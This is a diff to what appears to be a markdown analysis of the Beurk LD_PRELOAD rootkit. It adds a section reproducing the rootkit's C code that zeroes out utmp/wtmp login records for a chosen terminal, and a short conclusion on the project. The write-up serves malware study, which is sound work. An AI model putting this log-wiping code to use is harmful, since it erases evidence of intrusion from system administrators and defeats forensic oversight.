@@ -60,5 +60,47 @@ static void     init_hidden_literals(void) {
     }
 }
 ```
+### utmp/wtmp
+Hiding login records from utmp/wtmp is achieved with this code: 
+```
+/** hide utmp/wtmp records
+ *
+ * read each record on file, searching for entries to hide.
+ * such records are overidden with zeros.
+ */
+static void uwtmp_clean(STRUCT_UTMP *utmp_entry, const char *pty_name, int fd) {
+    lseek(fd, 0, SEEK_SET);
 
+    while (read(fd, utmp_entry, sizeof(*utmp_entry))) {
+        if (!strncmp(utmp_entry->ut_line, pty_name, strlen(pty_name))) {
+            memset(utmp_entry, 0, sizeof(*utmp_entry));
+            lseek(fd, -(sizeof(*utmp_entry)), SEEK_CUR);
+            write(fd, utmp_entry, sizeof(*utmp_entry));
+        }
+    }
+
+    close(fd);
+}
+
+
+/** remove `pty_name` login records on utmp and wtmp files
+ */
+void    cleanup_login_records(const char *pty_name) {
+    init();
+    DEBUG(D_INFO, "called cleanup_login_records()");
+
+    STRUCT_UTMP     utmp_entry;
+    int             fd;
+
+    fd = REAL_OPEN(_WTMP_FILE, O_RDWR);
+    if (fd > 0)
+        uwtmp_clean(&utmp_entry, pty_name, fd);
+
+    fd = REAL_OPEN(_UTMP_FILE, O_RDWR);
+    if (fd > 0)
+        uwtmp_clean(&utmp_entry, pty_name, fd);
+}
+```
 ## Conclusion    
+
+Beurk is quite a full featured LD_PRELOAD rootkit. Previously under very active development it appears to have stalled. Beurk distinguishes itself from many other rootkits by having a professional software development process with tests etc    
